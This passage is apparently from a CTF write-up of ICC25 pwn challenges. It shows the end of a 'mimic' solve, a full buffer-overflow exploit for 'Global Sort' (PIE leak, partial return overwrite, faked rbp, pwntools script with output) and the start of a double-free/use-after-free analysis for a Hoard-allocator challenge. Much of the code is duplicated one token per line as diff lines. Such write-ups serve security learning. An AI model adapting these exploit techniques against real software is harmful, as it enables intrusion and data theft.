+ 
+b
+"
+MP: 255
+"
+
+ 
+size_one
+ 
+=
+ 
+len
+(
+string_one
+)
+ 
++
+ 
+len
+(
+string_two
+)
+ 
++
+ 
+2
+
+ 
+payload
+ 
+=
+ 
+b
+"
+A
+"
+*
+(
+size_one
+)
+ 
++
+ 
+string_three
+ 
++
+ 
+b
+"
+\x01
+"
+
+ 
+io
+.
+sendline
+(
+payload
+)
+
+ 
+size_two
+ 
+=
+ 
+len
+(
+string_one
+)
+ 
++
+ 
+1
+
+ 
+payload
+ 
+=
+ 
+b
+"
+A
+"
+*
+(
+size_two
+)
+ 
++
+ 
+string_two
+
+ 
+io
+.
+sendline
+(
+payload
+)
+
+ 
+io
+.
+sendline
+(
+string_one
+)
+
+ 
+ 
+io
+.
+interactive
+()
+
+def
+ 
+main
+():
+
+ 
+ 
+init
+()
+
+ 
+solve
+()
+
+ 
+
+if
+ 
+__name__
+ 
+==
+ 
+'
+__main__
+'
+:
+
+ 
+main
+()
+```
+
+Running it, we get the flag:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+```
+
+| mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic $ python3 solve.py [ * ] '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal' Arch: amd64-64-little
+ RELRO: Partial RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ Stripped: No [ +] Starting local process '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal' : pid 14124 [ * ] Switching to interactive mode
+Mimic: If you can mimic me, I will give you the flag!
+Mimic: Almost! I give you another chance.
+Mimic: Almost! I give you another chance.
+Mimic: Well done ! You perfectly mimicked me : ) ICC { dummy flag for test } [ * ] Got EOF while reading in interactive |
+
+```
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic
+$ 
+python3 solve.py 
+
+[
+*
+]
+ 
+'/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal'
+
+ Arch: amd64-64-little
+ RELRO: Partial RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ Stripped: No
+
+[
++] Starting 
+local 
+process 
+'/home/mark/Desktop/Kali/Desktop/CTF/ICC25/Treasure/mimic/chal'
+: pid 14124
+
+[
+*
+]
+ Switching to interactive mode
+Mimic: If you can mimic me, I will give you the flag!
+Mimic: Almost! I give you another chance.
+Mimic: Almost! I give you another chance.
+Mimic: Well 
+done
+!
+ You perfectly mimicked me :
+)
+
+ICC
+{
+dummy flag 
+for 
+test
+}
+
+[
+*
+]
+ Got EOF 
+while 
+reading 
+in 
+interactive
+```
+
+### Global Sort
+
+#### Challenge Information
+
+Name : global-sort
+
+Desc : Can you print flag?
+
+Author : kam1tsur3
+
+Challenge files are available: link
+
+#### Program Exploitation
+
+This are the protections enabled
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+```
+
+| mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort$ checksec chal
+[*] '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort/chal'
+ Arch: amd64-64-little
+ RELRO: Full RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ SHSTK: Enabled
+ IBT: Enabled
+ Stripped: No
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort$ |
+
+```
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort$ checksec chal
+[*] '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort/chal'
+ Arch: amd64-64-little
+ RELRO: Full RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ SHSTK: Enabled
+ IBT: Enabled
+ Stripped: No
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort$
+```
+
+We are given the source code as well
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58
+```
+
+| #include <stdio.h> #include <stdlib.h> #include <string.h> #include <locale.h> void read_str ( char * buf , int size ) { char c ; for ( int i = 0 ; i < size ; i ++ ){ c = getchar (); if ( c == '\n' ) { break ; } buf [ i ] = c ; } return ; } int compare_strings ( const void * a , const void * b ) { return strcoll ( * ( const char ** ) a , * ( const char ** ) b ); } void do_sort () { unsigned char buffer [ 80 ]; unsigned char * pair [ 2 ] = { 0 }; memset ( buffer , 0 , sizeof ( buffer )); pair [ 0 ] = getenv ( "FLAG" ); if ( pair [ 0 ] == NULL ) { puts ( "getenv error!" ); exit ( 1 ); } puts ( "Input: " ); read_str ( buffer , 96 ); if ( buffer [ 0 ] < 'a' || buffer [ 0 ] > 'z' ) { puts ( "Your input should start with lower case!! \n " ); exit ( 1 ); } pair [ 1 ] = buffer ; qsort ( pair , 2 , sizeof ( char * ), compare_strings ); write ( 1 , pair [ 1 ], strlen ( pair [ 1 ])); return ; } void main () { setlocale ( LC_COLLATE , "C" ); do_sort (); } __attribute__ (( constructor )) void init () { setbuf ( stdin , NULL ); setbuf ( stdout , NULL ); setbuf ( stderr , NULL ); } |
+
+```
+#include
+ 
+<stdio.h>
+
+#include
+ 
+<stdlib.h>
+
+#include
+ 
+<string.h>
+
+#include
+ 
+<locale.h>
+
+void
+ 
+read_str
+(
+char
+ 
+*
+buf
+,
+ 
+int
+ 
+size
+)
+
+{
+
+ 
+char
+ 
+c
+;
+
+ 
+for
+(
+int
+ 
+i
+ 
+=
+ 
+0
+;
+ 
+i
+ 
+<
+ 
+size
+;
+ 
+i
+++
+){
+
+ 
+c
+ 
+=
+ 
+getchar
+();
+
+ 
+if
+(
+c
+ 
+==
+ 
+'\n'
+)
+ 
+{
+
+ 
+break
+;
+
+ 
+}
+
+ 
+buf
+[
+i
+]
+ 
+=
+ 
+c
+;
+
+ 
+}
+
+ 
+return
+;
+
+}
+
+int
+ 
+compare_strings
+(
+const
+ 
+void
+ 
+*
+a
+,
+ 
+const
+ 
+void
+ 
+*
+b
+)
+ 
+{
+
+ 
+return
+ 
+strcoll
+(
+*
+(
+const
+ 
+char
+ 
+**
+)
+a
+,
+ 
+*
+(
+const
+ 
+char
+ 
+**
+)
+b
+);
+
+}
+
+void
+ 
+do_sort
+()
+
+{
+
+ 
+unsigned
+ 
+char
+ 
+buffer
+[
+80
+];
+
+ 
+unsigned
+ 
+char
+*
+ 
+pair
+[
+2
+]
+ 
+=
+ 
+{
+0
+};
+
+ 
+memset
+(
+buffer
+,
+ 
+0
+,
+ 
+sizeof
+(
+buffer
+));
+
+ 
+pair
+[
+0
+]
+ 
+=
+ 
+getenv
+(
+"FLAG"
+);
+
+ 
+if
+(
+pair
+[
+0
+]
+ 
+==
+ 
+NULL
+)
+ 
+{
+
+ 
+puts
+(
+"getenv error!"
+);
+
+ 
+exit
+(
+1
+);
+
+ 
+}
+
+ 
+puts
+(
+"Input: "
+);
+
+ 
+read_str
+(
+buffer
+,
+ 
+96
+);
+
+ 
+if
+(
+buffer
+[
+0
+]
+ 
+<
+ 
+'a'
+ 
+||
+ 
+buffer
+[
+0
+]
+ 
+>
+ 
+'z'
+)
+ 
+{
+
+ 
+puts
+(
+"Your input should start with lower case!!
+\n
+"
+);
+
+ 
+exit
+(
+1
+);
+
+ 
+}
+
+ 
+pair
+[
+1
+]
+ 
+=
+ 
+buffer
+;
+
+ 
+qsort
+(
+pair
+,
+ 
+2
+,
+ 
+sizeof
+(
+char
+ 
+*
+),
+ 
+compare_strings
+);
+
+ 
+write
+(
+1
+,
+ 
+pair
+[
+1
+],
+ 
+strlen
+(
+pair
+[
+1
+]));
+
+ 
+return
+;
+
+}
+
+void
+ 
+main
+()
+
+{
+
+ 
+setlocale
+(
+LC_COLLATE
+,
+ 
+"C"
+);
+
+ 
+do_sort
+();
+
+}
+
+__attribute__
+((
+constructor
+))
+
+void
+ 
+init
+()
+
+{
+
+ 
+setbuf
+(
+stdin
+,
+ 
+NULL
+);
+
+ 
+setbuf
+(
+stdout
+,
+ 
+NULL
+);
+
+ 
+setbuf
+(
+stderr
+,
+ 
+NULL
+);
+
+}
+```
+
+Here’s an overview of what it does:
+
+Execute setlocale(LC_COLLATE, "C")
+
+Retrieve FLAG from the environment variable
+
+Receive input from the user. If the first character is not in the range ‘a’ to ‘z’, exit the program.
+
+Sort FLAG and the user input using the qsort function and the strcoll function
+
+After sorting, output the larger value using the write function
+
+The format of the FLAG obtained in step 2 is known to be ICC{xx} .
+
+However, since user input is enforced to start with a lowercase letter, sorting results in the user input being larger, meaning the user input will always be the output in step 5.
+
+The do_sort function contains a trivial buffer overflow vulnerability.
+
+| 1
+2 |
+
+```
+1
+2
+```
+
+| unsigned char buffer [ 80 ]; read_str ( buffer , 96 ); |
+
+```
+unsigned
+ 
+char
+ 
+buffer
+[
+80
+];
+
+read_str
+(
+buffer
+,
+ 
+96
+);
+```
+
+As this challenge has PIE enabled, you can’t simply craft simple ROP chain.
+
+But we can overwrite the return address from the do_sort by modifying the lower byte of the return address.
+
+The program also ends up calling write where the size is based on the strlen of pair[1] , this leads to a memory leak (pie leak).
+
+In the first stage I leaked pie and did a partial overwrite to call back do_sort .
+
+The second stage I faked rbp to some rw address in the bss and called do_sort
+
+Reason for that is to get a pointer (getenv) saved to a known location in the bss.
+
+Last step I faked rbp and called the write gadget
+
+| 1
+2
+3
+4
+5 |
+
+```
+1
+2
+3
+4
+5
+```
+
+| .text:00000000000013EE mov rax, [ rbp+var_58]
+.text:00000000000013F2 mov rsi, rax ; buf
+.text:00000000000013F5 mov edi, 1 ; fd
+.text:00000000000013FA mov eax, 0
+.text:00000000000013FF call _write |
+
+```
+.text:00000000000013EE mov rax, 
+[
+rbp+var_58]
+.text:00000000000013F2 mov rsi, rax 
+;
+ buf
+.text:00000000000013F5 mov edi, 1 
+;
+ fd
+.text:00000000000013FA mov eax, 0
+.text:00000000000013FF call _write
+```
+
+Making rax which ends up being rsi the pointer to the flag in the environment variable stored in the bss.
+
+With that I got the flag.
+
+Here’s my solve:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+```
+
+| #!/usr/bin/env python3
+# -*- coding: utf-8 -*- from pwn import * exe = context . binary = ELF ( ' chal ' ) context . terminal = [ ' gnome-terminal ' , ' --maximize ' , ' -e ' ] context . log_level = ' info ' def start ( argv = [], * a , ** kw ): if args . GDB : return gdb . debug ([ exe . path ] + argv , gdbscript = gdbscript , * a , ** kw ) else : return process ([ exe . path ] + argv , * a , ** kw ) gdbscript = ''' brva 0x13FF
+continue ''' . format ( ** locals ()) #===========================================================
+# EXPLOIT GOES HERE
+#=========================================================== def init (): global io io = start () def solve (): # get leaks io . sendline ( b " a " * 80 + b " A " * 8 + p8 ( 0x23 )) io . recvuntil ( b " A " * 8 ) leak = u64 ( io . recv ( 6 ). ljust ( 8 , b " \x00 " )) exe . address = leak - 0x1423 info ( " elf base: %#x " , exe . address ) # fake rbp and place pointer to the bss rw = exe . address + 0x4900 io . send ( b " a " * 80 + p64 ( rw ) + p64 ( exe . sym [ " do_sort " ] + 8 )) # leak flag io . send ( b " a " * 80 + p64 ( exe . address + 0x48a0 + 0x58 ) + p64 ( exe . sym [ " do_sort " ] + 216 )) io . interactive () def main (): init () solve () if __name__ == ' __main__ ' : main () |
+
+```
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+
+from
+ 
+pwn
+ 
+import
+ 
+*
+
+exe
+ 
+=
+ 
+context
+.
+binary
+ 
+=
+ 
+ELF
+(
+'
+chal
+'
+)
+
+context
+.
+terminal
+ 
+=
+ 
+[
+'
+gnome-terminal
+'
+,
+ 
+'
+--maximize
+'
+,
+ 
+'
+-e
+'
+]
+
+context
+.
+log_level
+ 
+=
+ 
+'
+info
+'
+
+def
+ 
+start
+(
+argv
+=
+[],
+ 
+*
+a
+,
+ 
+**
+kw
+):
+
+ 
+if
+ 
+args
+.
+GDB
+:
+
+ 
+return
+ 
+gdb
+.
+debug
+([
+exe
+.
+path
+]
+ 
++
+ 
+argv
+,
+ 
+gdbscript
+=
+gdbscript
+,
+ 
+*
+a
+,
+ 
+**
+kw
+)
+
+ 
+else
+:
+ 
+ 
+return
+ 
+process
+([
+exe
+.
+path
+]
+ 
++
+ 
+argv
+,
+ 
+*
+a
+,
+ 
+**
+kw
+)
+
+gdbscript
+ 
+=
+ 
+'''
+
+brva 0x13FF
+continue
+
+'''
+.
+format
+(
+**
+locals
+())
+
+#===========================================================
+# EXPLOIT GOES HERE
+#===========================================================
+
+def
+ 
+init
+():
+
+ 
+global
+ 
+io
+
+ 
+io
+ 
+=
+ 
+start
+()
+
+def
+ 
+solve
+():
+
+ 
+# get leaks
+
+ 
+io
+.
+sendline
+(
+b
+"
+a
+"
+*
+80
+ 
++
+ 
+b
+"
+A
+"
+*
+8
+ 
++
+ 
+p8
+(
+0x23
+))
+
+ 
+io
+.
+recvuntil
+(
+b
+"
+A
+"
+*
+8
+)
+
+ 
+leak
+ 
+=
+ 
+u64
+(
+io
+.
+recv
+(
+6
+).
+ljust
+(
+8
+,
+ 
+b
+"
+\x00
+"
+))
+
+ 
+exe
+.
+address
+ 
+=
+ 
+leak
+ 
+-
+ 
+0x1423
+
+ 
+info
+(
+"
+elf base: %#x
+"
+,
+ 
+exe
+.
+address
+)
+
+ 
+# fake rbp and place pointer to the bss
+
+ 
+rw
+ 
+=
+ 
+exe
+.
+address
+ 
++
+ 
+0x4900
+
+ 
+io
+.
+send
+(
+b
+"
+a
+"
+*
+80
+ 
++
+ 
+p64
+(
+rw
+)
+ 
++
+ 
+p64
+(
+exe
+.
+sym
+[
+"
+do_sort
+"
+]
++
+8
+))
+
+ 
+# leak flag 
+
+ 
+io
+.
+send
+(
+b
+"
+a
+"
+*
+80
+ 
++
+ 
+p64
+(
+exe
+.
+address
+ 
++
+ 
+0x48a0
+ 
++
+ 
+0x58
+)
+ 
++
+ 
+p64
+(
+exe
+.
+sym
+[
+"
+do_sort
+"
+]
++
+216
+))
+
+ 
+io
+.
+interactive
+()
+
+def
+ 
+main
+():
+
+ 
+ 
+init
+()
+
+ 
+solve
+()
+
+ 
+
+if
+ 
+__name__
+ 
+==
+ 
+'
+__main__
+'
+:
+
+ 
+main
+()
+```
+
+Running it works!
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+```
+
+| mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort $ python3 solve.py [ * ] '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort/chal' Arch: amd64-64-little
+ RELRO: Full RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ SHSTK: Enabled
+ IBT: Enabled
+ Stripped: No [ +] Starting local process '/home/mark/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort/chal' : pid 17485 [ * ] elf base: 0x64e11afb2000 [ * ] Switching to interactive mode
+Input: 
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaInput: 
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa \x f8h \x fb \x 1a \x e1dICC { fake_flag_for_testing } [ * ] Got EOF while reading in interactive |
+
+```
+mark@rwx:~/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort
+$ 
+python3 solve.py 
+
+[
+*
+]
+ 
+'/home/mark/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort/chal'
+
+ Arch: amd64-64-little
+ RELRO: Full RELRO
+ Stack: No canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ SHSTK: Enabled
+ IBT: Enabled
+ Stripped: No
+
+[
++] Starting 
+local 
+process 
+'/home/mark/Desktop/Kali/Desktop/CTF/ICC25/GlobalSort/global-sort/chal'
+: pid 17485
+
+[
+*
+]
+ elf base: 0x64e11afb2000
+
+[
+*
+]
+ Switching to interactive mode
+Input: 
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaInput: 
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+\x
+f8h
+\x
+fb
+\x
+1a
+\x
+e1dICC
+{
+fake_flag_for_testing
+}
+
+[
+*
+]
+ Got EOF 
+while 
+reading 
+in 
+interactive
+```
+
+### Hoard
+
+#### Challenge Information
+
+Name : Hoard
+
+Desc : Hoarding flags in a CTF is a shameful behavior and should be stopped.
+
+Author : ptr-yudai
+
+Link : http://hoard.org/
+
+Challenge files are available: link
+
+#### Program Exploitation
+
+We are provided with this files
+
+| 1
+2
+3
+4
+5
+6
+7
+8 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+```
+
+| ~/Desktop/CTF/ICC25/Hoard/hoard ❯ ls -l
+.rw-r--r-- mark mark 165 B Thu Jan 1 00:00:00 1970 compose.yml
+.rw-r--r-- mark mark 424 B Thu Jan 1 00:00:00 1970 Dockerfile
+.rw-r--r-- mark mark 11 B Thu Jan 1 00:00:00 1970 flag.txt
+.rwxr-xr-x mark mark 16 KB Thu Jan 1 00:00:00 1970 hoard
+.rwxr-xr-x mark mark 473 KB Thu Jan 1 00:00:00 1970 libhoard.so
+.rw-r--r-- mark mark 749 B Thu Jan 1 00:00:00 1970 main.c
+.rw-r--r-- mark mark 43 B Thu Jan 1 00:00:00 1970 run |
+
+```
+~/Desktop/CTF/ICC25/Hoard/hoard ❯ ls -l
+.rw-r--r-- mark mark 165 B Thu Jan 1 00:00:00 1970 compose.yml
+.rw-r--r-- mark mark 424 B Thu Jan 1 00:00:00 1970 Dockerfile
+.rw-r--r-- mark mark 11 B Thu Jan 1 00:00:00 1970 flag.txt
+.rwxr-xr-x mark mark 16 KB Thu Jan 1 00:00:00 1970 hoard
+.rwxr-xr-x mark mark 473 KB Thu Jan 1 00:00:00 1970 libhoard.so
+.rw-r--r-- mark mark 749 B Thu Jan 1 00:00:00 1970 main.c
+.rw-r--r-- mark mark 43 B Thu Jan 1 00:00:00 1970 run
+```
+
+Kinda weird the timestamp all shows Thu Jan 1 1970 when today’s date is Wed Nov 12 2025
+
+Looking through the docker file:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+```
+
+| FROM ubuntu:24.04@sha256:04f510bf1f2528604dc2ff46b517dbdbb85c262d62eacc4aa4d3629783036096 AS base
+RUN apt-get update && apt-get install libstdc++6
+WORKDIR /app
+ADD --chmod=555 run .
+ADD --chmod=555 hoard .
+ADD --chmod=555 libhoard.so .
+ADD --chmod=444 flag.txt /flag.txt
+RUN mv /flag.txt /flag-$(md5sum /flag.txt | awk '{print $1}').txt
+
+FROM pwn.red/jail
+COPY --from=base / /srv
+ENV JAIL_TIME=300 JAIL_CPU=100 JAIL_MEM=10M |
+
+```
+FROM ubuntu:24.04@sha256:04f510bf1f2528604dc2ff46b517dbdbb85c262d62eacc4aa4d3629783036096 AS base
+RUN apt-get update && apt-get install libstdc++6
+WORKDIR /app
+ADD --chmod=555 run .
+ADD --chmod=555 hoard .
+ADD --chmod=555 libhoard.so .
+ADD --chmod=444 flag.txt /flag.txt
+RUN mv /flag.txt /flag-$(md5sum /flag.txt | awk '{print $1}').txt
+
+FROM pwn.red/jail
+COPY --from=base / /srv
+ENV JAIL_TIME=300 JAIL_CPU=100 JAIL_MEM=10M
+```
+
+It basically just generates a random file name (this probably suggesting our goal is to get code execution) before setting up the red pwn jail.
+
+So the important files we need to check now are: run, hoard & libhoard.so
+
+The first file: basically sets the LD_PRELOAD variable to the shared library libhoard.so
+
+| 1
+2 |
+
+```
+1
+2
+```
+
+| #!/bin/sh LD_PRELOAD = ./libhoard.so ./hoard |
+
+```
+#!/bin/sh
+
+LD_PRELOAD
+=
+./libhoard.so ./hoard
+```
+
+We are given the binary source code so there’s no need for reverse engineering…
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+```
+
+| #include <stdlib.h> #include <string.h> #include <unistd.h> void reads ( const char * prompt , char * buf , size_t len ) { write ( 1 , prompt , strlen ( prompt )); for ( size_t i = 0 ; i < len ; i ++ ) { if ( read ( 0 , buf + i , 1 ) != 1 ) _exit ( 1 ); if ( buf [ i ] == '\n' ) { buf [ i ] = '\0' ; break ; } } } unsigned readi ( const char * prompt ) { char buf [ 0x10 ] = { 0 }; reads ( prompt , buf , sizeof ( buf ) - 1 ); return ( unsigned ) atoi ( buf ); } char * note ; int main () { for ( size_t i = 0 ; i < 0x100 ; i ++ ) { switch ( readi ( "> " )) { case 1 : reads ( "data: " , note = malloc ( 8 ), 8 ); break ; case 2 : write ( 1 , note , strlen ( note )); write ( 1 , " \n " , 1 ); break ; case 3 : free ( note ); break ; default: _exit ( 0 ); } } _exit ( 0 ); } |
+
+```
+#include
+ 
+<stdlib.h>
+
+#include
+ 
+<string.h>
+
+#include
+ 
+<unistd.h>
+
+void
+ 
+reads
+(
+const
+ 
+char
+ 
+*
+prompt
+,
+ 
+char
+ 
+*
+buf
+,
+ 
+size_t
+ 
+len
+)
+ 
+{
+
+ 
+write
+(
+1
+,
+ 
+prompt
+,
+ 
+strlen
+(
+prompt
+));
+
+ 
+for
+ 
+(
+size_t
+ 
+i
+ 
+=
+ 
+0
+;
+ 
+i
+ 
+<
+ 
+len
+;
+ 
+i
+++
+)
+ 
+{
+
+ 
+if
+ 
+(
+read
+(
+0
+,
+ 
+buf
+ 
++
+ 
+i
+,
+ 
+1
+)
+ 
+!=
+ 
+1
+)
+
+ 
+_exit
+(
+1
+);
+
+ 
+if
+ 
+(
+buf
+[
+i
+]
+ 
+==
+ 
+'\n'
+)
+ 
+{
+
+ 
+buf
+[
+i
+]
+ 
+=
+ 
+'\0'
+;
+
+ 
+break
+;
+
+ 
+}
+
+ 
+}
+
+}
+
+unsigned
+ 
+readi
+(
+const
+ 
+char
+ 
+*
+prompt
+)
+ 
+{
+
+ 
+char
+ 
+buf
+[
+0x10
+]
+ 
+=
+ 
+{
+ 
+0
+ 
+};
+
+ 
+reads
+(
+prompt
+,
+ 
+buf
+,
+ 
+sizeof
+(
+buf
+)
+-
+1
+);
+
+ 
+return
+ 
+(
+unsigned
+)
+atoi
+(
+buf
+);
+
+}
+
+char
+ 
+*
+note
+;
+
+int
+ 
+main
+()
+ 
+{
+
+ 
+for
+ 
+(
+size_t
+ 
+i
+ 
+=
+ 
+0
+;
+ 
+i
+ 
+<
+ 
+0x100
+;
+ 
+i
+++
+)
+ 
+{
+
+ 
+switch
+ 
+(
+readi
+(
+"> "
+))
+ 
+{
+
+ 
+case
+ 
+1
+:
+ 
+reads
+(
+"data: "
+,
+ 
+note
+ 
+=
+ 
+malloc
+(
+8
+),
+ 
+8
+);
+ 
+break
+;
+
+ 
+case
+ 
+2
+:
+ 
+write
+(
+1
+,
+ 
+note
+,
+ 
+strlen
+(
+note
+));
+ 
+write
+(
+1
+,
+ 
+"
+\n
+"
+,
+ 
+1
+);
+ 
+break
+;
+
+ 
+case
+ 
+3
+:
+ 
+free
+(
+note
+);
+ 
+break
+;
+
+ 
+default:
+ 
+_exit
+(
+0
+);
+
+ 
+}
+
+ 
+}
+
+ 
+_exit
+(
+0
+);
+
+}
+```
+
+Pretty straight forward code
+
+We can make up to 256 allocations where the size is constant
+
+The pointer is stored in the global variable note
+
+We can free the pointer stored in note as many times as we want
+
+Some things to take note of:
+
+No IO functions being used
+
+_exit() is used
+
+So now that we know how the code works, how to exploit it?
+
+Well the bug there is pretty obvious, after it frees the chunk it doesn’t set the pointer to null this means we can double free a chunk and as well a Read-After-Free.
+
+From the challenge description and setup code we see that it makes use of the libhoard.so file
+
+I wasn’t familiar with what Hoard meant but luckily the link to the source was given
+
+So Hoard is essentially a memory allocator, others we have are dlmalloc, ptmalloc, jemalloc etc.
+
+The project is open source so we can grab the source code from: here
+
+Since this is a memory allocator understanding a bit of how the (de)allocations works is necessary (i guess?)
+
+I won’t explain that here, you can read this paper
+
+Hoard allocates memory from the system in chunks we call superblocks. Each superblock is an array of some number of blocks (objects) and contains a free list of its available blocks maintained in LIFO order to improve locality.
+
+All superblocks are the same size (S), a multiple of the system page size. Objects larger than half the size of a superblock are managed directly using the virtual memory system (i.e., they are allocated via mmap and freed usingmunmap).
+
+All of the blocks in a superblock are in the same size class. By using size classes that are a power of b apart (where b is greater than 1) and rounding the requested size up to the near-est size class, we bound worst-case internal fragmentation within a block to a factor of b.
+
+In order to reduce external fragmentation, we recycle completely empty superblocks for re-use by any size class.
+
+Anyways let’s get to exploitation..
+
+First malloc is hooked by the libhoard.so library to call this function
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+```
+
+| #if defined(__GNUG__) void * xxmalloc ( size_t sz ) #else void * __attribute__ (( flatten )) xxmalloc ( size_t sz ) __attribute__ (( alloc_size ( 1 ))) __attribute (( malloc )) #endif { if ( isCustomHeapInitialized ()) { void * ptr = getCustomHeap () -> malloc ( sz ); if ( ptr == nullptr ) { fprintf ( stderr , "INTERNAL FAILURE. \n " ); abort (); } return ptr ; } // We still haven't initialized the heap. Satisfy this memory // request from the local buffer. void * ptr = initBufferPtr ; initBufferPtr += sz ; if ( initBufferPtr > initBuffer + MAX_LOCAL_BUFFER_SIZE ) { abort (); } { static bool initialized = false ; if ( ! initialized ) { initialized = true ; #if !defined(_WIN32) /* fprintf(stderr, versionMessage); */ #endif } } return ptr ; } |
+
+```
+#if defined(__GNUG__)
+
+ 
+void
+ 
+*
+ 
+xxmalloc
+ 
+(
+size_t
+ 
+sz
+)
+
+#else
+
+ 
+void
+ 
+*
+ 
+__attribute__
+((
+flatten
+))
+ 
+xxmalloc
+ 
+(
+size_t
+ 
+sz
+)
+ 
+__attribute__
+((
+alloc_size
+(
+1
+)))
+ 
+__attribute
+((
+malloc
+))
+
+#endif
+
+ 
+{
+
+ 
+if
+ 
+(
+isCustomHeapInitialized
+())
+ 
+{
+
+ 
+void
+ 
+*
+ 
+ptr
+ 
+=
+ 
+getCustomHeap
+()
+->
+malloc
+ 
+(
+sz
+);
+
+ 
+if
+ 
+(
+ptr
+ 
+==
+ 
+nullptr
+)
+ 
+{
+
+ 
+fprintf
+(
+stderr
+,
+ 
+"INTERNAL FAILURE.
+\n
+"
+);
+
+ 
+abort
+();
+
+ 
+}
+
+ 
+return
+ 
+ptr
+;
+
+ 
+}
+
+ 
+// We still haven't initialized the heap. Satisfy this memory
+
+ 
+// request from the local buffer.
+
+ 
+void
+ 
+*
+ 
+ptr
+ 
+=
+ 
+initBufferPtr
+;
+
+ 
+initBufferPtr
+ 
++=
+ 
+sz
+;
+
+ 
+if
+ 
+(
+initBufferPtr
+ 
+>
+ 
+initBuffer
+ 
++
+ 
+MAX_LOCAL_BUFFER_SIZE
+)
+ 
+{
+
+ 
+abort
+();
+
+ 
+}
+
+ 
+{
+
+ 
+static
+ 
+bool
+ 
+initialized
+ 
+=
+ 
+false
+;
+
+ 
+if
+ 
+(
+!
+initialized
+)
+ 
+{
+
+ 
+initialized
